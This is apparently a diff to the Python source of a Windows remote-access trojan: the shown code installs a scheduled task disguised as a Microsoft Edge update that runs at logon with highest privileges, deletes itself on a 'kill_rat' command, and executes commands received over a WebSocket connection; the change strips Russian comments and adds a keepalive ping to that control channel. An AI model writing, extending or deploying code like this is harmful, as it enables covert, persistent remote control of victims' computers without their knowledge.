@@ -142,10 +142,8 @@ def send_ws_bin_direct(payload):
     except Exception:
         return False
 
-# ================= АВТОЗАГРУЗКА =================
 def install_autostart():
     try:
-        # Определяем путь к файлу
         if getattr(sys, "frozen", False):
             exe_path = sys.executable
         else:
@@ -153,10 +151,7 @@ def install_autostart():
             if not os.path.exists(pythonw): pythonw = sys.executable
             exe_path = f'"{pythonw}" "{os.path.abspath(__file__)}"'
         
-        # Имя задачи маскируем под системную Microsoft
         task_name = "MicrosoftEdgeUpdateTaskMachineCore"
-        
-        # Создаем задачу в планировщике заданий (запуск при входе в систему)
         cmd = f'schtasks /create /tn "{task_name}" /tr "{exe_path}" /sc onlogon /rl highest /f'
         
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
@@ -173,7 +168,6 @@ def remove_autostart():
         flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
         subprocess.run(cmd, shell=True, creationflags=flags, capture_output=True)
     except: pass
-# =================================================
 
 def effect_shake(duration=5):
     if sys.platform != "win32": return
@@ -456,14 +450,12 @@ def toggle_taskmgr():
         send_ws_json({"type": "log", "text": f"[PROTECT] ошибка: {e}"})
 
 def kill_rat():
-    remove_autostart() # Удаляем задачу из планировщика
-    
+    remove_autostart()
     try:
         exe_path = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(__file__)
         if os.path.exists(exe_path):
             os.remove(exe_path)
     except: pass
-    
     os._exit(0)
 
 def sys_info(cmd):
@@ -777,12 +769,25 @@ async def connect():
                 ws_conn = ws
                 print("[WS] Connected successfully!", flush=True)
                 send_ws_json({"type": "log", "text": f"[AGENT] подключён как {CLIENT_ID}"})
+                
+                # --- ДОБАВЛЕННЫЙ ПИНГОВАЛЬЩИК ---
+                async def ping_task():
+                    while True:
+                        try:
+                            await asyncio.sleep(15)
+                            await ws.send(json.dumps({"type": "ping"}))
+                        except Exception:
+                            break
+                ping_task_obj = asyncio.create_task(ping_task())
+                
                 async for msg in ws:
                     if isinstance(msg, str):
                         try:
                             d = json.loads(msg)
                             if "cmd" in d: threading.Thread(target=handle_command, args=(d["cmd"],), daemon=True).start()
                         except: pass
+                
+                ping_task_obj.cancel()
         except Exception as e:
             print(f"[WS] Connection error: {e}", flush=True)
         finally: ws_conn = None
